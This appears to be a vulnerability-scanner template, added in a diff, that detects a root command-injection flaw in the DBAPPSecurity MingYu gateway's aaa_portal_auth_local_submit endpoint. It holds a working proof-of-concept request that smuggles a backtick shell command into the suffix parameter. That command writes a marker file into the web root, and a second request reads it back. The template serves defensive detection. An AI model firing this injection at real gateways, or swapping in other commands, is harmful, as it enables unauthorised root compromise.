@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-dbapp-aaaportal-local-submit-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: GET
+      Url: /webui/?g=aaa_portal_auth_local_submit&bkg_flag=0&suffix=%60echo%20ts7f3a9c2e8b1d4p6%20%3E%2Fusr%2Flocal%2Fwebui%2Fts7f3a9c2e8b1d4p6.txt%60
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: suffix 参数反引号内容被拼入 shell，向 Web 根写入探测标记文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取写入的标记文件验证命令真实执行
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: 安恒明御安全网关
+Lang:
+    - java
+Tags:
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 安恒明御安全网关 aaa_portal_auth_local_submit 远程命令执行漏洞
+        Description: |
+            安恒明御安全网关 /webui/?g=aaa_portal_auth_local_submit 的 suffix 参数未过滤，反引号内命令被以 root 身份执行。
+            判定依据：探测版只向 /usr/local/webui（Web 根）写入一个仅含固定标记的文本文件并回取验证，两步都命中才判定漏洞，标记内容无破坏性。
+            已知边界：Web 根路径不同的版本需调整写入路径；文件会残留在 Web 根。
+        Solution: |
+            对 suffix 参数做严格过滤；升级官方补丁。
+        AffectedProducts: ""
+    en:
+        Name: DBAPPSecurity MingYu Gateway aaa_portal_auth_local_submit RCE
+        Description: |
+            The suffix parameter of aaa_portal_auth_local_submit is not sanitized; backtick commands run as root. Detection: the probe writes a text file containing only a fixed marker into the web root and fetches it back; both steps must hit.
+            Known limits: adjust the write path if the web root differs; the marker file remains.
+        Solution: |
+            Sanitize the suffix parameter; apply vendor patches.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
